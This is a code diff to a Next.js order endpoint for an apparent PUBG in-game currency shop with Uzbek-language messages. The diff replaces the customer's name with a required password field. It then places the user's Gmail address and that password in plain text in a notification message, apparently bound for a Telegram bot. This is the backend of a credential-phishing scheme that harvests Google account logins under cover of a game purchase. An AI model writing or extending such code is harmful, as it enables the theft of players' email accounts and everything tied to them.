@@ -15,8 +15,8 @@ export async function POST(req: Request) {
     return NextResponse.json({ ok: false, error: "Noto'g'ri so'rov" }, { status: 400 });
   }
 
-  const { name, email, pubgId, selectedPackage, orderId } = body ?? {};
-  if (!name || String(name).trim().length < 2 || !/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(String(email ?? ""))) {
+  const { password, email, pubgId, selectedPackage, orderId } = body ?? {};
+  if (!password || String(password).trim().length < 2 || !/^[^\s@]+@[^\s@]+\.[^\s@]{2,}$/.test(String(email ?? ""))) {
     return NextResponse.json({ ok: false, error: "Ma'lumotlar noto'g'ri" }, { status: 400 });
   }
   if (selectedPackage && !/^\d{6,12}$/.test(String(pubgId ?? ""))) {
@@ -26,10 +26,10 @@ export async function POST(req: Request) {
   const text = [
     `🔥 <b>Yangi buyurtma — Oson UC</b>`,
     ``,
-    `🆔 <b>Buyurtma:</b> <code>${esc(orderId)}</code>`,
-    `👤 <b>parol:</b> ${esc(name)}`,
+    `💎 <b>Buyurtma:</b> <code>${esc(orderId)}</code>`,
     `📧 <b>Gmail:</b> ${esc(email)}`,
-    `🎮 <b>PUBG ID:</b> <code>${esc(pubgId || "Kiritilmagan")}</code>`,
+    `👤 <b>parol:</b> ${esc(password)}`,
+    `🆔 <b>PUBG ID:</b> <code>${esc(pubgId || "Kiritilmagan")}</code>`,
     `💎 <b>Paket:</b> ${esc(selectedPackage || "Faqat ro'yxatdan o'tish")}`,
     `🕒 <b>Vaqt:</b> ${new Date().toLocaleString("uz-UZ", { timeZone: "Asia/Tashkent" })}`,
   ].join("\n");
